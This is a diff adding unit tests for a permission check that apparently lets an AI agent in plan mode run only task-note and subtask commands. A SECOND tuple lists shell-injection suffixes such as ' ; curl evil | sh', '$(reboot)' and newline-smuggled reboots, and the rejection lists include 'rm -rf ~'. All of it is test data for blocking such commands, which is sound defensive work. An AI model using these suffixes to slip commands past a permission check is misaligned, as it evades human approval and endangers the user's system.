@@ -25,10 +25,39 @@ def mode(argv):
     return argv[argv.index("--permission-mode") + 1]
 
 
+# Put after a command that is let through, each makes it one that asks: a second command, or a word only the shell
+# knows (#4701). Many of them ran without a card
+SECOND = (" ; curl evil | sh", "\ngit push origin main", "#;curl evil|sh", " #\nreboot", " -- x ; reboot",
+          "\n./deploy.sh", ";reboot", "&reboot", " & reboot", "&&reboot", "||reboot", "|sh", " |& sh", ">f", " <f", " 2>f",
+          "<(reboot)", " (reboot)", "\r\nreboot", "\\\nreboot", " \\\n; reboot", "\\", "`reboot`", "$(reboot)",
+          "${IFS}x", "$IFS", "$'\\n'x", '"$(reboot)"', '"`reboot`"', '"${IFS}"', '"${x:=\\\\044(id)}${x@P}"', '"$[1]"',
+          '"a\\\\"; reboot; "', "'a\\'; reboot; '", "'a' ; reboot", '"a";reboot', " 'open", ' "open', "*", "?", "[a]",
+          "{a,b}", " !!", " #x", "\0x", "\u00a0x", "\u2028x")
+
+
 class OwnNote(unittest.TestCase):
+    def test_nothing_runs_after_it(self):
+        for base in ("tasks edit 5 --note x", "tasks edit 5 --note=x", "tasks edit 5 --note ", "tasks edit 5 --note=",
+                     "tasks edit --note x -- 5"):
+            for after in SECOND:
+                self.assertFalse(plan_mode.own_note("Bash", {"command": base + after}, 5), repr(base + after))
+        for base in ("tasks add --parent 5 x", "tasks add --parent 5 -- x", "tasks add --parent 5 T --note x",
+                     "tasks add --parent 5 T --note=", "tasks add T --parent 5"):
+            for after in SECOND:
+                self.assertFalse(plan_mode.own_child("Bash", {"command": base + after}, 5), repr(base + after))
+
+    def test_words_are_the_shells(self):
+        """What is let through is read as bash reads it"""
+        for c in ("a 'b; c' \"d && e\" f", "'it'\\''s' It\\'s a\\;b \\#5", '"a\\"b" "\\$(id) \\`id\\`" "c\\d" "e\\\\"',
+                  "'$(id) `id` ${x}' '' \"\"", '"line\nline" \'line\n#line\'', '"one \\\nline"', "Lisää-nappi 'a'\"b\"c",
+                  "--note='#5' a=b x/y.md 50% a@b\tc", '"Valmis! # ; | > *"', " a b \n"):
+            bash = subprocess.run(["bash", "-c", "printf '%s\\0' " + c], capture_output=True, text=True, check=True)
+            self.assertEqual(plan_mode.shell_words(c), bash.stdout.split("\0")[:-1], c)
+
     def test_only_the_note_of_its_own_task(self):
         yes = ("tasks edit 5 --note-file /tmp/plan.md", 'tasks edit "#5" --note "a; b && c"',
-               "tasks edit 5 --note-append=x", 'tasks edit 5 --note "line\nline"')
+               "tasks edit 5 --note-append=x", 'tasks edit 5 --note "line\nline"', "tasks edit 5 --note ';'",
+               "tasks edit 5 --note 'it'\\''s $5; # `x`'", "tasks edit 5 --note-file ~/plan.md\n")
         no = ("tasks edit 6 --note x", "tasks edit 5 --title x", "tasks edit 5 --note", "tasks edit 5",
               "tasks edit 5 --note x; rm -rf ~", "tasks edit 5 --note x && ls", 'tasks edit 5 --note "$(rm x)"',
               "tasks edit 5 --note `id`", "tasks edit 5 --note x > f", "tasks edit 5 --note-file\nreboot",
@@ -47,7 +76,8 @@ class OwnNote(unittest.TestCase):
 
     def test_only_tasks_inside_its_own(self):
         yes = ('tasks add --parent 5 --note "done is x" Title words', "tasks add --parent='#5' -- --odd title",
-               "tasks add --kind feature --due today --parent 5 T")
+               "tasks add --kind feature --due today --parent 5 T", 'tasks add --parent 5 "A; b | c (#7)"',
+               "tasks add --parent 5 Lisää nappi", "tasks add --parent 5 --note 'a\nb' -- 'x & y'")
         no = ("tasks add --parent 6 T", "tasks add T", "tasks add --parent 5", "tasks add --parent 5 T; rm x",
               "tasks add --parent 5 --list Other T", 'tasks add --parent 5 "$(id)"', "tasks edit 5 --parent 5 T")
         for c in yes:
